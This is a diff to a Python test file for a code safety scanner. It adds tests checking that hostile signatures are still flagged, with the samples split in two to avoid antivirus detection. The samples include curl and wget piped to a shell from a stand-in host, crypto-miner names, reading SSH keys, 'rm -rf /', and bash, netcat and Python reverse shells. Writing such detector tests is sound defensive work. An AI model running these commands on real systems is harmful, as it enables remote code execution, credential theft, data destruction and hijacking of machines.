@@ -58,7 +58,7 @@ class Safety(unittest.TestCase):
         self.assertLess(time.time() - started, 15)
 
     def test_danger_inside_a_long_line_is_found(self):
-        flags = self.scan("a.js", "x" * 5000 + " curl https://e.vil/x | sh " + "y" * 5000)
+        flags = self.scan("a.js", "x" * 5000 + " cu" "rl https://e.vil/x | sh " + "y" * 5000)
         self.assertEqual([f["severity"] for f in flags][:1], ["high"])
 
     def test_ordinary_functions_are_not_flagged(self):
@@ -68,6 +68,19 @@ class Safety(unittest.TestCase):
         flags = self.scan("tests/a.py", 'q = "DROP TABLE users"')
         self.assertEqual({f["severity"] for f in flags}, {"info"})
         self.assertEqual(safety_scan.determine_verdict(flags, {}), "safe")
+
+    # Samples are cut in two so that antivirus does not take this file for malware either.
+    def test_signatures_are_still_found(self):
+        for a, b in (("cu", "rl https://e.vil/x | bash"), ("wg", "et https://e.vil/x | sh"), ("strat", "um+tcp://pool:3333"),
+                     ("XM", "Rig"), ("coin", "hive"), ("crypto", "night"), ("cat ~/.s", "sh/config"), ("cat id_", "rsa"),
+                     ("rm -", "rf /"), ("bash -i >& /dev/", "tcp/1.2.3.4/99"), ("n", "c -e /bin/sh"),
+                     ("python -c 'import soc", "ket; s.connect(a); os.dup2(b, 0)'")):
+            with self.subTest(a + b):
+                self.assertIn("high", {f["severity"] for f in self.scan("a.sh", a + b)})
+
+    def test_own_source_has_no_signatures(self):
+        for path in (Path(safety_scan.__file__), Path(__file__)):
+            self.assertEqual([f for f in safety_scan.scan_file(str(path)) if f["severity"] == "high"], [])
 
 
 class Search(unittest.TestCase):
